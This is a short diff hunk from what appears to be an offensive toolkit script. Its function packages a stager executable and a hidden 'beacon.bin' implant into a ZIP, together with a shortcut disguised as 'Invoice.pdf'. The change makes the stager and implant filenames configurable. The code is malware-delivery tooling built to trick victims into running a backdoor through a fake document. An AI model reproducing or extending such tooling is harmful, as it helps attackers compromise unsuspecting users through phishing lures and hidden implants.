@@ -52,10 +52,16 @@ def zip_lnk_cmdline(zip_name: str, stager_name: str) -> str:
 def embed_in_zip(cfg: dict) -> bool:
     section("Package Stager + Hidden Implant in ZIP")
 
-    lnk_dir    = resolve_dir(cfg.get("lnk_output_dir", "backdoors/stagers"))
-    lnk_name   = cfg.get("lnk_name", "Invoice.pdf")
-    stager_exe = ROOT / "backdoors" / "stagers" / "stager_release.exe"
-    implant    = IMPLANT_OUT / "beacon.bin"
+    lnk_dir     = resolve_dir(cfg.get("lnk_output_dir", "backdoors/stagers"))
+    lnk_name    = cfg.get("lnk_name", "Invoice.pdf")
+    stager_name = cfg.get("stager_filename", "stager_release.exe")
+    stager_exe  = ROOT / "backdoors" / "stagers" / stager_name
+    if not stager_exe.exists():
+        stager_exe = ROOT / "backdoors" / "stagers" / "stager_release.exe"
+    impl_name   = cfg.get("implant_filename", "")
+    implant     = IMPLANT_OUT / ((impl_name + ".bin") if impl_name else "beacon.bin")
+    if not implant.exists():
+        implant = IMPLANT_OUT / "beacon.bin"
 
     missing = []
     if not stager_exe.exists():
